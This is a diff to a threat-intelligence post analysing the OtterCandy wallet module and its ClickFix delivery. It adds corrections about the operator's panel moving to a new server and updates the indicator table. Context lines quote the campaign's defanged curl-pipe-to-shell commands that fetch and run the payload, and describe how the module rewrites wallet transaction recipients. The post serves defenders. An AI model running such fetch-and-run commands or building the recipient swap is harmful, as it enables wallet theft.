@@ -4,9 +4,11 @@ date: 2026-12-17
 draft: false
 slug: "ottercandy-wallet-module-swaps-recipients"
 description: "The December build of the OtterCandy wallet module, served by team1's panel, still takes the wallet password at unlock. It can now also rewrite the recipient of EVM, Solana and TRON transactions inside MetaMask, Rabby, Trust Wallet, Binance Wallet, Phantom and TronLink before the wallet shows them for approval. Plus the collector's new name, and the WordPress plugins and Polygon contract on the ClickFix side."
-tldr: "`mco_104.js`, uploaded on 4 December with a team1 chain, reports to `13.140.43[.]237:5000`, team1's server since 6 November. Next to the password hook it can now inject `txSwapCode()`, which wraps the wallet's `chrome.runtime` message listeners and replaces the destination of native and ERC-20 sends, Solana System transfers and TRON transfers with an operator address, then posts the theft to `/api/mmc/txalert`. In this copy the three addresses are empty, so the swap is off for this victim. Binance Wallet joins the target list and every request now carries an `x-mmc-token`. The collector is now VantageSync 1.0.8. On the WordPress side, the plugins that carry the ClickFix overlay lock plugin installs and remove rival injectors, and the overlay's panel address has moved through 92 hosts in 136 updates on one Polygon contract since June."
+tldr: "`mco_104.js`, uploaded on 4 December with a team1 chain, reports to `13.140.43[.]237:5000`, team1's server from 6 November to 11 December. Next to the password hook it can now inject `txSwapCode()`, which wraps the wallet's `chrome.runtime` message listeners and replaces the destination of native and ERC-20 sends, Solana System transfers and TRON transfers with an operator address, then posts the theft to `/api/mmc/txalert`. In this copy the three addresses are empty, so the swap is off for this victim. Binance Wallet joins the target list and every request now carries an `x-mmc-token`. The collector is now VantageSync 1.0.8. On the WordPress side, the plugins that carry the ClickFix overlay lock plugin installs and remove rival injectors, and the overlay's panel address has moved through 92 hosts in 136 updates on one Polygon contract since June."
 iocs: "/iocs/ottercandy-wallet-module-swaps-recipients.csv"
 ---
+
+> **Updated 25 December 2026.** On 11 December team1's contract moved to `85.208.158[.]200:5000`. The first version said the key still returned `13.140.43[.]237`; I had not re-read the contract the day I published.
 
 > **Updated 18 December 2026.** The first version counted 63 panel domains from daily samples of the contract's state. Its event log has 136 updates and 92 hosts; the daily samples missed every domain that came and went within a day. The numbers below are from the log.
 
@@ -33,7 +35,7 @@ cmd /c "curl.exe -fsSL https://updpkg[.]net/w/f4683ebb || curl.exe -fsSL https:/
 (curl -fsSL https://updpkg[.]net/f4683ebb || curl -fsSL https://dist-cdn[.]net/f4683ebb) | sh
 ```
 
-The Windows script relaunches itself hidden through a VBS file, puts a portable Node.js 24.11.0 in `%LOCALAPPDATA%\rt\n` when there is no usable `node`, fetches `d.js` and starts it with `--source=LK`, the campaign tag that ends up in `%LOCALAPPDATA%\WinSvcCache\source`. `d.js` is the usual dropper with the resolver embedded as a string. The resolver asks Polygon contract `0x4917f0F4…8b76` for key `b9f494d3657202f17485afe7292e2aa`, which is team1, with session `172c692dd8ca26cc` and the fallback `hxxps://kkhf7a.s[.]gy/172c692dd8ca26cc`. Today that key returns `13.140.43[.]237:5000`, and that is the server hard-coded in `mco_104.js`.
+The Windows script relaunches itself hidden through a VBS file, puts a portable Node.js 24.11.0 in `%LOCALAPPDATA%\rt\n` when there is no usable `node`, fetches `d.js` and starts it with `--source=LK`, the campaign tag that ends up in `%LOCALAPPDATA%\WinSvcCache\source`. `d.js` is the usual dropper with the resolver embedded as a string. The resolver asks Polygon contract `0x4917f0F4…8b76` for key `b9f494d3657202f17485afe7292e2aa`, which is team1, with session `172c692dd8ca26cc` and the fallback `hxxps://kkhf7a.s[.]gy/172c692dd8ca26cc`. When the chain was uploaded that key returned `13.140.43[.]237:5000`, the server hard-coded in `mco_104.js`. On 11 December team1 moved to `85.208.158[.]200:5000`; the [live page](/deaddrops/#polygon) follows it.
 
 ## What changed in the wallet module
 
@@ -100,7 +102,8 @@ On a machine where anyone pasted one of these commands, assume the wallet was pa
 | --- | --- |
 | `hxxps://updpkg[.]net/w/f4683ebb`, `hxxps://dist-cdn[.]net/w/f4683ebb`, `/f4683ebb`, `/p/f4683ebb` | campaign `f4683ebb` staging |
 | `hxxps://kkhf7a.s[.]gy/172c692dd8ca26cc` | loader fallback, session `172c692dd8ca26cc` |
-| `13.140.43[.]237:5000` (`/api/mmc/report`, `/api/mmc/progress`, `/api/mmc/txalert`) | team1 panel, wallet module |
+| `13.140.43[.]237:5000` (`/api/mmc/report`, `/api/mmc/progress`, `/api/mmc/txalert`) | team1 panel until 11 December, wallet module |
+| `85.208.158[.]200:5000` | team1 panel since 11 December |
 | `0xB6bC9e1D0b2fB96Ab7C47E04Cb0BE477410bC1f2` (Polygon) | ErrTraffic panel domain contract, 92 hosts since June |
 | `0xf70730A4E5b89B6C6E02EdaeD582badf6465e9D9` (Polygon) | ErrTraffic fallback config |
 | `browser.older-codes[.]beer` | ErrTraffic panel on 17 December |
